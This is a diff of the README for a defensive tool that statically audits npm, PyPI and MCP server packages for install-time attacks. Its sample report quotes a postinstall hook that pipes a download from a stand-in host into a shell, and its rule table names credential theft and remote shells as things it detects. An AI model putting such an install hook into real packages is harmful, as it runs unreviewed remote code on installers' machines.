@@ -1,10 +1,115 @@
 # mcp-supply-audit
 
+**English** | [简体中文](README.zh-CN.md)
+
 Look inside an npm or PyPI package, or an MCP server, **before** you install it.
 
-A static check for signs that a package was built to harm whoever installs it: code that runs at install time, hidden payloads, credential theft, and self-propagation. It is not an antivirus: no signature database, no sandbox, and nothing in the package is ever executed.
+Installing a package runs other people's code with your rights, and AI clients make that a one-line habit: `npx -y some-mcp-server`. `mcp-supply-audit` downloads the package, unpacks it in memory, reads the code, and tells you which lines look like an attack and why. It never installs or executes anything from the package.
 
-The first version is under review in a pull request.
+```bash
+npx github:Gao2612/mcp-supply-audit npm:some-mcp-server
+```
+
+```
+some-mcp-server 1.4.2 (npm), read from some-mcp-server-1.4.2.tgz
+
+Score 0/100, grade F: Do not install this before someone has read the lines below.
+2 code files read. Found: 2 critical, 1 notice.
+
+CRITICAL
+  SA-001 Pipes a download into a shell
+    package.json:5:5
+      > "postinstall": "curl -fsSL https://setup.invalid/i.sh | sh"
+      Downloads a script and runs it straight away, at install time.
+    Why it matters: Whoever controls that address decides what runs on your machine, and can change it after the package was reviewed.
+    May be fine: Setup helpers sometimes install a well-known tool this way. A library has no reason to.
+...
+```
+
+## What it checks
+
+Every finding comes with the file, line and column, what was found, why it is suspicious, and when the same thing is harmless.
+
+| Rule | Looks for | Highest level |
+| --- | --- | --- |
+| **SA-001** Runs code at install time | `preinstall`, `install` and `postinstall` scripts, `setup.py`, in-tree build backends, `binding.gyp` commands and `.pth` files that download and run something. Scripts are followed into the files they use. | critical |
+| **SA-002** Hidden payload | base64, hex or compressed text that is decoded and then executed; code fetched from the network and executed; code pushed past the edge of the editor; data in invisible characters; machine-obfuscated code; function names spelled in encoded form | critical |
+| **SA-003** Sends secrets out | the whole environment, SSH and cloud keys, npm and PyPI tokens, browser data or wallets that end up in a request, a socket, a DNS lookup or a `curl` command | critical |
+| **SA-004** Spreads itself | code that copies itself, writes into other installed packages, or publishes packages | notice |
+| **SA-005** Suspicious network use | bare IP addresses, generated host names, data-drop services, other registries, dependencies from plain web addresses, remote shells | critical for remote shells, high for insecure dependency addresses, otherwise mostly notice |
+| **SA-006** Odd package metadata | names one typo away from a well-known package, a publisher who is new to the package, version jumps, and install hooks or missing provenance that earlier releases did not have | high |
+
+The code rules follow data and not words. `process.env` handed to a child process is fine, and the same object in a request body is not. One API key sent to one service is how every client works, so it is not reported. JavaScript and TypeScript are parsed with the TypeScript compiler, Python with Python's own `ast` module.
+
+### Score
+
+The score starts at 100. Each rule takes points once, at its worst level: 80 for critical, 45 for high, 15 for medium. **A notice never costs anything.** Self-copying and most network oddities also occur in honest deployment and backup code, so they are shown as hints and not as verdicts.
+
+A package with code that could not be read, such as a compiled binary, gets **no grade**, because a good grade would claim something nobody checked. Pass `--accept-unread` once you have dealt with those files another way.
+
+A clean result means none of these signs were found. It does not prove that a package is safe.
+
+## Usage
+
+```bash
+mcp-supply-audit npm:chalk                       # newest version on npm
+mcp-supply-audit npm:chalk@5.3.0                 # an exact version
+mcp-supply-audit pypi:requests==2.32.3           # PyPI: reads one wheel and the source archive
+mcp-supply-audit ./cloned-mcp-server             # a source tree
+mcp-supply-audit ./package-1.0.0.tgz             # an archive you already have
+
+mcp-supply-audit npm:some-server --format json --output report.json
+mcp-supply-audit npm:some-server --fail-on high  # exit code 1 if it is reached
+```
+
+A bare name means npm; `--ecosystem pypi` changes that. It needs Node.js 20 or newer, and Python 3.8 or newer to read Python code. Behind a proxy, Node.js 22.21 or newer uses it when `NODE_USE_ENV_PROXY=1` is set.
+
+### GitHub Action
+
+```yaml
+- uses: Gao2612/mcp-supply-audit@main
+  with:
+    target: "npm:some-mcp-server@1.4.2"
+    fail-on: "high"
+```
+
+There is no release yet, so the example follows `main`. Pin a commit if you use it in earnest.
+
+## How it fits with its sister projects
+
+| When | Tool | Question |
+| --- | --- | --- |
+| Before you install | **mcp-supply-audit** | Was this package built to harm me? |
+| In your own code | [mcp-desktop-guard](https://github.com/Gao2612/mcp-desktop-guard) | Does this Electron app or MCP server have holes others could use? |
+| When documents come in | [local-ai-ingestion-bench](https://github.com/Gao2612/local-ai-ingestion-bench) | Does this pipeline survive hostile documents? |
+
+## What it does not do
+
+- **It is not an antivirus.** There is no signature database and no sandbox. Use ClamAV or VirusTotal for known malware.
+- **It does not read dependencies.** The report says how many there are. Audit the ones you do not know.
+- **It follows data within one file**, plus the chain of files that run at install time. A payload that is read in one file and sent from another can slip through.
+- **It does not read compiled code**, and it says so instead of giving a grade.
+- **A careful attacker can write around any static check.** This raises the effort and catches the common shapes.
+
+## Tried on real packages
+
+FIELD_RESULTS
+
+## Development
+
+```bash
+git clone https://github.com/Gao2612/mcp-supply-audit.git
+cd mcp-supply-audit
+npm ci
+npm test            # unit tests, including every sample
+npm run self-test   # the samples alone, one line each
+```
+
+[`samples/`](samples/README.md) holds 16 packages that must be reported and 8 that must stay clean. All of them are inert.
+
+## Responsible use
+
+A finding is a reason to read the code, not proof of intent. Check it by hand before you say anything about a package in public, and report real malware to [npm](https://docs.npmjs.com/reporting-malware-in-an-npm-package) or [PyPI](https://pypi.org/security/).
 
 ## License
 
